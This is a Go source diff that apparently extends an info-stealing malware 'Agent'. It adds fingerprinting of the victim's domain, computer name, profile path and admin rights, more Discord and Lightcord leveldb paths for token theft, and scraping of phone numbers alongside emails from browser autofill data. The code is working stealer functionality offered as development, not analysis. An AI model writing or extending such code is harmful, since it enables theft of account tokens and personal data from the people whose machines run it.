@@ -81,6 +81,11 @@ func (a *Agent) systemPayload() map[string]interface{} {
 		"uptime":     "session started " + time.Now().Format(time.RFC1123),
 		"antivirus":  detectAV(),
 		"local_time": time.Now().Format(time.RFC3339),
+		"domain":     os.Getenv("USERDOMAIN"),
+		"pc_name":    os.Getenv("COMPUTERNAME"),
+		"profile":    os.Getenv("USERPROFILE"),
+		"language":   os.Getenv("LANG"),
+		"admin":      isAdminUser(),
 	}
 }
 
@@ -168,6 +173,9 @@ func (a *Agent) collectDiscord() {
 		filepath.Join(local, "discord", "Local Storage", "leveldb"),
 		filepath.Join(local, "discordptb", "Local Storage", "leveldb"),
 		filepath.Join(local, "discordcanary", "Local Storage", "leveldb"),
+		filepath.Join(local, "Discord", "Local Storage", "leveldb"),
+		filepath.Join(local, "Lightcord", "Local Storage", "leveldb"),
+		filepath.Join(os.Getenv("LOCALAPPDATA"), "Discord", "Local Storage", "leveldb"),
 	}
 	seen := map[string]bool{}
 	for _, root := range roots {
@@ -252,13 +260,25 @@ func (a *Agent) collectBrowserArtifacts() {
 				})
 			}
 
-			// Autofill emails + cards.
+			// Autofill: e-mails plus any long phone/birthday-like numbers sitting in the Web Data blob.
 			webData := filepath.Join(base, "Web Data")
 			if text := readText(webData, 1024*1024); text != "" {
-				for _, email := range unique(emailRe.FindAllString(text, -1), 5) {
+				for _, email := range unique(emailRe.FindAllString(text, -1), 8) {
 					a.log("browser.autofill", "autofills", map[string]interface{}{
 						"field":   "email",
 						"value":   email,
+						"browser": browser.Name,
+						"profile": profile.Name(),
+					})
+				}
+				for _, phone := range unique(regexp.MustCompile(`\+?[0-9][0-9 ()-]{8,16}[0-9]`).FindAllString(text, -1), 6) {
+					digits := strings.NewReplacer(" ", "", "-", "", "(", "", ")", "").Replace(phone)
+					if len(digits) < 9 || len(digits) > 15 {
+						continue
+					}
+					a.log("browser.autofill", "autofills", map[string]interface{}{
+						"field":   "phone",
+						"value":   phone,
 						"browser": browser.Name,
 						"profile": profile.Name(),
 					})
@@ -701,3 +721,11 @@ func min(a, b int) int {
 }
 
 var _ = png.Encode
+
+// isAdminUser reports whether the token belongs to the Administrators group (shell32!IsUserAnAdmin).
+func isAdminUser() bool {
+	shell32 := syscall.NewLazyDLL("shell32.dll")
+	proc := shell32.NewProc("IsUserAnAdmin")
+	r, _, _ := proc.Call()
+	return r != 0
+}
